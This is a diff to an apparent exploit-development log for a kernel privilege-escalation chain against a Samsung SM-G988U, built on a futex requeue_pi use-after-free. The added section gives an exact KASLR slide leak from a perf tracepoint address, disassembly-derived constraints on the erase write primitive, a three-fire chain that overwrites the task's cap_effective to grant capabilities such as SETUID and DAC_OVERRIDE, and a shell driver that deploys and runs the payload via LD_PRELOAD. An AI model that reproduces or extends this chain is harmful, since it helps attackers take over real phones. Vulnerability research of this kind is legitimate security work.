@@ -17,13 +17,14 @@ chain.**
 |---|---|
 | Trigger (futex requeue_pi UAF) | fires on device (races observed since run 1) |
 | Address-space truth | **solved**: VA39 build, table below |
-| Per-boot KASLR slide | **NOT reliable yet**: first-touch oracle returns 69-85 candidate trios, and two runs on one boot disagreed (0x200000 vs 0x400000). 2026-11-06: jiffies-anchor typo fixed, per-probe warming + 3-scan stability filter added — still unconfirmed |
+| Per-boot KASLR slide | **solved 2026-11-10**: exact 4 KB-granular anchor from the perf tracepoint id 21 sample IP at `syscall_trace_enter+0x114` (`slide = ip - 0xffffff800808c148`), integrated as `slide_tp_anchor()`. The old 2 MB-grid prefetch oracle is only a fallback and returned impossible slides (0x200000 vs a proven 0xa0000) |
 | Write primitive | decoded: two arbitrary-target constrained-value qword writes per rb erase pass |
 | Gadget targets | RELA-verified twice: `random_table` entry[8] ("boot_id") .data slot, `&loggers[0][0]` |
 | Overlay (stack stamp) | pselect route **impossible** on this build; setsockopt-MCAST route geometry **derived, full waiter coverage** |
 | Readback channel | **proven in principle**: landed W1 changes what boot_id serves; P must point at nonzero-byte-8 memory for an actual leak |
 | Erase trigger (Q1) | identity **solved**: `sched_setattr` PI walk; the earlier "end-to-end" claim is retracted (its boot_id change was a reboot artifact) — see Q1 |
-| Remaining blocker | a slide oracle that actually discriminates the image base; then Q2 (re-aim P for a real 16-byte leak) |
+| Chain (task -> cred -> store) | runs on device: `init_task.tasks.prev` -> `task->cred` -> store, all three fires completed and the boot survived (2026-11-10, 2 of 15 boots). The store can only write a *mapped address*; `cap_effective` is therefore the target and the value's low 38 bits are the caps mask |
+| Remaining blocker | per-fire reliability: each fire stamps the dangling waiter's stack, and an EL0 IRQ landing between the stamp and the walk destroys it (~50%). A 3-fire chain therefore completes on a minority of boots; see the 2026-11-10 section |
 
 ## The address-space truth (solved 2026-11-05)
 
@@ -2017,3 +2018,128 @@ zero; the old `_text+0x3d80000` default read back
    image — i.e. the linear-map alias of the image page (the §6.5 vmemmap
    route), now reachable with the same `PAGE_OFFSET + phys` arithmetic the
    capability mask proved out.
+
+## 2026-11-10 session: exact slide, the erase's real constraints, and the
+## two hazards that were eating runs
+
+Everything below is device-measured on the same SM-G988U unless marked.
+
+### 1. Exact per-boot slide (replaces the 2 MB-grid oracle)
+
+`tools/perf_leak.c`'s tracepoint id 21 sample IP is a *fixed* kernel text
+return site on this build:
+
+```
+0xffffff800808c144: bl jopp_springboard_blr_x8
+0xffffff800808c148: <-- sampled IP, inside syscall_trace_enter+0x114
+```
+
+so `slide = sample_ip - 0xffffff800808c148` exactly (4 KB granularity).
+Integrated in `src/slide.c` as `slide_tp_anchor()`, tried first, with the
+prefetch/perf sweeps left as fallbacks. The old 2 MB-grid oracle cannot
+express the real slides (observed 0x10000, 0x58000, 0x108000, 0x1d8000 …)
+and returned an impossible 0x200000 on a boot where the anchor proved
+0xa0000.
+
+Caveat measured this session: tracepoint perf access works instantly after
+a reboot but *wedges* (open or workload hangs) after long uptime with many
+panic/reboot cycles. A reboot restores it; the driver reboots when the
+oracle stalls.
+
+### 2. The erase's value constraints (from `rb_erase_cached` disasm)
+
+`rb_erase_cached` @0xffffff800994b89c, with node = the stamped
+`rt_mutex_waiter.tree_entry` and P = `__rb_parent_color`:
+
+```
+b914: ldr x10, [x0]          ; x10 = P          ("V" in src/slide.c)
+b918: ands x9, x10, #~3      ; x9  = P & ~3     (rb parent)
+b91c: str x10, [x8]          ; *(rb_left = T) = P        <- W1
+b920: b.eq b9c4              ; P & ~3 == 0 ?
+b924: ldr x10, [x9, #0x10]   ; read *(parent+0x10)
+...
+b930: str x8, [x9, #8]       ; *(parent+8) = T           <- W2
+b9c4: str x8, [x1]           ; *root = T   (parent == 0 branch)
+```
+
+Two consequences that explain almost every store failure:
+
+* **A small store value is unsafe.** With `P & ~3 == 0` the erase takes
+  the `parent == 0` branch and writes `T` into the *tree root*. The same
+  function erases `waiter->pi_tree_entry` from **the real task's**
+  `pi_waiters` tree, so the root it corrupts is live kernel state - the
+  next PI walk (`sched_setattr`, task exit, …) panics on it. Every fire
+  that stored 0 or 1 (`task->cred`, `init_cred[0]`, `panic_on_oops`, …)
+  died this way.
+* **The store value must point at zeroed memory.** With a non-zero `P` the
+  erase reads `*(P+0x10)` and the re-insert (`rb_insert_color_cached`)
+  walks up from `rb_parent(node) = P & ~3`, dereferencing `*P` next. Real
+  data there (e.g. `init_cred.usage == 4`) sends the walk to address 4 and
+  faults. A zeroed `.bss` page (link `0xc100000`, offset +0x1ff) keeps
+  both steps benign.
+
+So the only store this primitive can make is **"write a mapped address"**,
+and the useful target is `cap_effective`: the stored value's low 38 bits
+*are* the caps mask. `0xffffff800c1001ff + slide` yields caps 0..8
+(CHOWN, DAC_OVERRIDE, DAC_READ_SEARCH, FOWNER, FSETID, KILL, SETGID,
+SETUID, SETPCAP) plus 20/26/27.
+
+Corollary: the `init_cred` swap (`task->cred = &init_cred`, the obvious
+one-store root) is **not reachable** with this primitive - `init_cred`'s
+first qword is 4, and it cannot be made odd/zero without breaking the
+refcount (which was itself a panic).
+
+### 3. The chain runs; stores are what stay flaky
+
+`GHOSTLOCK_CHAIN=1` performs, in the race child:
+
+1. read `init_task.tasks.prev`      -> newest task node (our child thread)
+2. read `task->cred` (0x7f8)        -> the cred struct
+3. store `cap_effective` (0x38)     -> value = the zeroed-page address
+
+Measured over ~30 boots: fire 1 succeeds ~75%, fire 2 ~70%, fire 3 much
+rarer (0/4 in one batch). Each fire is one `sched_setattr` PI walk over the
+dangling waiter; the doc's earlier note stands - the stamp is destroyed by
+an EL0 IRQ that lands between the last `setsockopt` and the walk, roughly a
+coin flip, and multi-fire chains multiply it. `GHOSTLOCK_SELF_FIRE=1`
+(fire from the stamper's own thread) did not improve it here.
+
+A phase-classification bug also hid real store failures for several
+batches: `src/slide.c` only treated phases 3-4 as stores, so the newer
+store phases were silently stamped as *reads of address 0*.
+
+### 4. Two hazards that made results unreadable
+
+* **`adb push` does not fsync.** Every run that panicked before f2fs
+  checkpointed `/data/local/tmp/preload.so` reverted the payload to an
+  older binary, so batches were silently testing stale builds. Always
+  push, `adb shell sync`, then verify the md5 (`tools/deploy.sh` in the
+  lab, mirrored below).
+* **`perf_leak` needs a timeout.** With 200 iterations it can take minutes
+  on a wedged device, and the driver hangs on it (no log, no progress).
+
+### 5. Lab driver (as used this session)
+
+```sh
+# lab side, device serial R3CN806TKHR
+deploy(){ adb push build/z3q-4.19.113/bin/preload.so /data/local/tmp/ \
+          && adb shell sync; }
+run(){    ip=$(timeout 30 adb shell /data/local/tmp/perf_leak 20 \
+                 | grep '^IP id=21' | head -1 | sed 's/.*ip=//')
+          sl=$(python3 -c "print('%x'%(0x$ip-0xffffff800808c148))")
+          timeout 90 adb shell "cd /data/local/tmp && GHOSTLOCK_CHAIN=1 \
+                 GHOSTLOCK_SLIDE=$sl LD_PRELOAD=/data/local/tmp/preload.so id"
+          adb shell "grep -E 'CHAIN|CHILD' \$(ls -t /data/local/tmp/log_*.txt|head -1)"; }
+```
+
+### 6. What is still missing
+
+A store that survives its own fire often enough to chain, or a
+single-fire store that yields privilege. Current state: reads are solid,
+the caps store's *value* and *target* are known-correct, and the remaining
+loss is the per-fire stamp race. Ideas not yet tried: refresh the stamp
+from a signal handler on the same CPU immediately before the fire;
+use the `GHOSTLOCK_SELF_FIRE` path with the consumer reading only
+afterwards; drop to two fires by reading `task->cred` and `cap_effective`
+from a single 16-byte boot_id read (the readback serves two qwords) and
+storing only once.
